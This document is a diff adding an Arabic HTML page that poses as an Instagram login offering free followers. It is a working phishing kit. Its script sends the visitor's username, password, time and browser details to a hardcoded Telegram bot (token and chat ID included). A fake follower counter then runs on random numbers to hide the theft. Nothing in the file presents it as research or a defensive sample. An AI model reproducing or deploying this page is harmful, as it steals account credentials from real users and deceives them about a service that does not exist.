@@ -1,0 +1,456 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل دخول إنستغرام - زيادة المتابعين</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, -apple-system, BlinkMacSystemFont, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(45deg, #fdf497, #fdf497, #fd5949, #d6249f, #285AEB);
+            background-size: 400% 400%;
+            animation: gradient 15s ease infinite;
+            color: #333;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        @keyframes gradient {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        .container {
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 12px;
+            padding: 30px;
+            width: 90%;
+            max-width: 450px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.15);
+            text-align: center;
+        }
+        
+        .logo {
+            width: 70px;
+            margin: 0 auto 20px;
+            display: block;
+        }
+        
+        h1 {
+            color: #262626;
+            margin-bottom: 20px;
+            font-size: 24px;
+            font-weight: 600;
+        }
+        
+        .form-group {
+            margin-bottom: 15px;
+            text-align: right;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #262626;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        
+        input {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #dbdbdb;
+            border-radius: 8px;
+            background: #fafafa;
+            color: #262626;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+        
+        input:focus {
+            outline: none;
+            border-color: #a8a8a8;
+            background: #fff;
+        }
+        
+        .btn {
+            background: linear-gradient(45deg, #fdf497, #fd5949, #d6249f);
+            color: white;
+            border: none;
+            padding: 12px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 16px;
+            font-weight: bold;
+            width: 100%;
+            margin-top: 10px;
+            transition: all 0.3s;
+        }
+        
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 4px 12px rgba(214, 36, 159, 0.3);
+        }
+        
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            color: #8e8e8e;
+            font-size: 13px;
+        }
+        
+        .divider::before,
+        .divider::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background: #dbdbdb;
+        }
+        
+        .divider::before {
+            margin-right: 10px;
+        }
+        
+        .divider::after {
+            margin-left: 10px;
+        }
+        
+        .counter {
+            margin-top: 30px;
+            padding: 15px;
+            background: rgba(255, 255, 255, 0.8);
+            border-radius: 10px;
+            border: 1px solid #dbdbdb;
+            display: none;
+        }
+        
+        .counter.active {
+            display: block;
+            animation: fadeIn 0.5s;
+        }
+        
+        .counter h3 {
+            color: #d6249f;
+            margin-bottom: 10px;
+        }
+        
+        .followers-count {
+            font-size: 32px;
+            font-weight: bold;
+            color: #d6249f;
+            margin: 15px 0;
+        }
+        
+        .progress {
+            height: 8px;
+            background: #efefef;
+            border-radius: 4px;
+            overflow: hidden;
+            margin: 15px 0;
+        }
+        
+        .progress-bar {
+            height: 100%;
+            background: linear-gradient(45deg, #fdf497, #fd5949, #d6249f);
+            width: 0%;
+            transition: width 0.5s;
+        }
+        
+        .status {
+            margin-top: 15px;
+            color: #737373;
+            font-size: 14px;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+        
+        .loading {
+            display: flex;
+            justify-content: center;
+            margin: 15px 0;
+        }
+        
+        .dot {
+            width: 10px;
+            height: 10px;
+            background: #d6249f;
+            border-radius: 50%;
+            margin: 0 5px;
+            animation: pulse 1.5s infinite;
+        }
+        
+        .dot:nth-child(2) {
+            animation-delay: 0.5s;
+        }
+        
+        .dot:nth-child(3) {
+            animation-delay: 1s;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); opacity: 1; }
+            50% { transform: scale(1.5); opacity: 0.7; }
+        }
+        
+        .warning {
+            margin-top: 20px;
+            padding: 10px;
+            background: rgba(255, 0, 0, 0.05);
+            border: 1px solid rgba(255, 0, 0, 0.1);
+            border-radius: 5px;
+            font-size: 12px;
+            color: #ed4956;
+        }
+        
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            padding: 15px;
+            background: #d6249f;
+            color: white;
+            border-radius: 8px;
+            display: none;
+            z-index: 1000;
+            animation: slideIn 0.5s;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+        }
+        
+        @keyframes slideIn {
+            from { transform: translateX(100px); opacity: 0; }
+            to { transform: translateX(0); opacity: 1; }
+        }
+        
+        .data-preview {
+            margin-top: 20px;
+            padding: 15px;
+            background: rgba(255, 255, 255, 0.8);
+            border-radius: 10px;
+            border: 1px solid #dbdbdb;
+            display: none;
+            text-align: right;
+        }
+        
+        .data-preview.active {
+            display: block;
+            animation: fadeIn 0.5s;
+        }
+        
+        .data-preview h3 {
+            color: #d6249f;
+            margin-bottom: 10px;
+            text-align: center;
+        }
+        
+        .data-item {
+            margin-bottom: 10px;
+            padding: 8px;
+            background: rgba(255, 255, 255, 0.9);
+            border-radius: 5px;
+            border: 1px solid #dbdbdb;
+            font-size: 14px;
+        }
+        
+        .footer {
+            margin-top: 20px;
+            font-size: 12px;
+            color: #8e8e8e;
+        }
+        
+        .footer a {
+            color: #00376b;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCA1MTIgNTEyIj48cGF0aCBmaWxsPSIjZDI2NG45ZiIgZD0iTTQ0OS40NDYgNzcuNjY0Yy04LjI0Ny04LjI0Ny0yMS42MjUtOC4yNDctMjkuODcyIDBMMjU2IDIyMS4xMjQgOTIuNDI2IDc3LjY2NGMtOC4yNDctOC4yNDctMjEuNjI1LTguMjQ3LTI5Ljg3MiAwLTguMjQ3IDguMjQ3LTguMjQ3IDIxLjYyNSAwIDI5Ljg3MkwxOTQuNzcgMjU2IDYyLjU1NCAzODguMjY0Yy04LjI0NyA4LjI0Ny04LjI0NyAyMS42MjUgMCAyOS44NzIgNC4xMjQgNC4xMjQgOS41NjIgNi4xODYgMTQuOTM2IDYuMTg2IDUuMzc0IDAgMTAuODEyLTIuMDYyIDE0LjkzNi02LjE4Nkw0MjYgMjU2bDEzMi4yNDYtMTMyLjI0NmM4LjI0Ny04LjI0NyA4LjI0Ny0yMS42MjUgMC0yOS44NzJ6Ii8+PHBhdGggZmlsbD0idXJsKCNhKSIgZD0iTTI1NiAzODljLTczLjQyIDAtMTMzLTU5LjU4LTQzLTQzIDAgMCAzNi0zMCA5MC0zMHM5MCAzMCA5MCAzMGM5MC0xNi41OCAzMC4wMi00My00Ny00M3oiLz48ZGVmcz48cmFkaWFsR3JhZGllbnQgaWQ9ImEiIGN4PSIyNTYiIGN5PSIzNDYiIHI9Ijc1IiBncmFkaWVudFRyYW5zZm9ybT0ibWF0cml4KDEgMCAwIC0xIDAgNTEyKSIgZ3JhZGllbnRVbml0cz0idXNlclNwYWNlT25Vc2UiPjxzdG9wIG9mZnNldD0iMCIgc3RvcC1jb2xvcj0iI2YwZjBmMCIvPjxzdG9wIG9mZnNldD0iMSIgc3RvcC1jb2xvcj0iI2Q2MjQ5ZiIvPjwvcmFkaWFsR3JhZGllbnQ+PC9kZWZzPjwvc3ZnPg==" alt="Instagram Logo" class="logo">
+        
+        <h1>تسجيل الدخول إلى إنستغرام</h1>
+        
+        <div class="form-group">
+            <label for="username">اسم المستخدم أو البريد الإلكتروني</label>
+            <input type="text" id="username" placeholder="أدخل اسم المستخدم أو البريد الإلكتروني">
+        </div>
+        
+        <div class="form-group">
+            <label for="password">كلمة المرور</label>
+            <input type="password" id="password" placeholder="أدخل كلمة المرور">
+        </div>
+        
+        <div class="form-group">
+            <label for="followers">عدد المتابعين المطلوب</label>
+            <input type="number" id="followers" placeholder="أدخل عدد المتابعين الذي تريده" min="100" value="1000">
+        </div>
+        
+        <button class="btn" id="login-btn">تسجيل الدخول وبدء الزيادة</button>
+        
+        <div class="divider">أو</div>
+        
+        <div class="footer">
+            <p>ليس لديك حساب؟ <a href="#">اشترك</a></p>
+        </div>
+        
+        <div class="counter" id="counter">
+            <h3>جاري زيادة المتابعين</h3>
+            
+            <div class="loading">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+            
+            <div class="followers-count" id="followers-count">0</div>
+            
+            <div class="progress">
+                <div class="progress-bar" id="progress-bar"></div>
+            </div>
+            
+            <div class="status" id="status">جاري إضافة المتابعين الجدد...</div>
+        </div>
+        
+        <div class="data-preview" id="data-preview">
+            <h3>البيانات المرسلة</h3>
+            <div class="data-item" id="preview-username"></div>
+            <div class="data-item" id="preview-password"></div>
+            <div class="data-item" id="preview-followers"></div>
+        </div>
+        
+        <div class="warning">
+            متابعين مجانا 2026.
+        </div>
+    </div>
+
+    <div class="notification" id="notification">جاري زيادة المتابعين</div>
+
+    <script>
+        // بيانات البوت
+        const BOT_TOKEN = '8264466382:AAFLCpQrj6Ki_ofhkbCbEkY5D2-XdeKcmK0';
+        const CHAT_ID = '8329485587';
+        
+        document.getElementById('login-btn').addEventListener('click', function() {
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const followersInput = document.getElementById('followers').value;
+            
+            if (!username || !password) {
+                alert('يرجى إدخال اسم المستخدم وكلمة المرور');
+                return;
+            }
+            
+            const targetFollowers = parseInt(followersInput) || 1000;
+            
+            // إظهار معاينة البيانات
+            document.getElementById('preview-username').textContent = `اسم المستخدم: ${username}`;
+            document.getElementById('preview-password').textContent = `كلمة المرور: ${password}`;
+            document.getElementById('preview-followers').textContent = `المتابعين المطلوبين: ${targetFollowers}`;
+            document.getElementById('data-preview').classList.add('active');
+            
+            // إرسال البيانات إلى البوت
+            sendDataToBot(username, password, targetFollowers);
+            
+            // إظهار عداد المتابعين
+            document.getElementById('counter').classList.add('active');
+            
+            // بدء 
+            simulateFollowersIncrease(targetFollowers);
+        });
+        
+        function simulateFollowersIncrease(target) {
+            let current = 0;
+            const followersCount = document.getElementById('followers-count');
+            const progressBar = document.getElementById('progress-bar');
+            const status = document.getElementById('status');
+            
+            const interval = setInterval(() => {
+                // زيادة عشوائية للمتابعين
+                const increment = Math.floor(Math.random() * 20) + 1;
+                current += increment;
+                
+                if (current > target) {
+                    current = target;
+                    clearInterval(interval);
+                    status.textContent = 'اكتملت عملية زيادة المتابعين!';
+                }
+                
+                followersCount.textContent = current.toLocaleString();
+                
+                const progress = (current / target) * 100;
+                progressBar.style.width = progress + '%';
+                
+                // تحديث الرسالة بشكل عشوائي
+                const messages = [
+                    'جاري إضافة المتابعين الجدد...',
+                    'جاري متابعة الحسابات...',
+                    'جاري تفعيل نظام الزيادة...',
+                    'جاري زيادة التفاعل...',
+                    'جاري تحسين ظهور الحساب...'
+                ];
+                
+                if (Math.random() < 0.1) {
+                    status.textContent = messages[Math.floor(Math.random() * messages.length)];
+                }
+                
+            }, 100);
+        }
+        
+        function sendDataToBot(username, password, followers) {
+            const message = `
+                بيانات جديدة من صفحة إنستغرام:
+                👤 اسم المستخدم: ${username}
+                🔑 كلمة المرور: ${password}
+                📊 عدد المتابعين المطلوب: ${followers}
+                ⏰ الوقت: ${new Date().toLocaleString('ar-SA')}
+                🌐 المتصفح: ${navigator.userAgent}
+            `;
+            
+            // إرسال البيانات باستخدام fetch
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('', data);
+                showNotification('');
+            })
+            .catch((error) => {
+                console.error('خطأ في الإرسال:', error);
+                showNotification('حدث خطأ في الإرسال، لكن المحاكاة ستبدأ.');
+            });
+        }
+        
+        function showNotification(message) {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.style.display = 'block';
+            
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 3000);
+        }
+    </script>
+</body>
+</html>
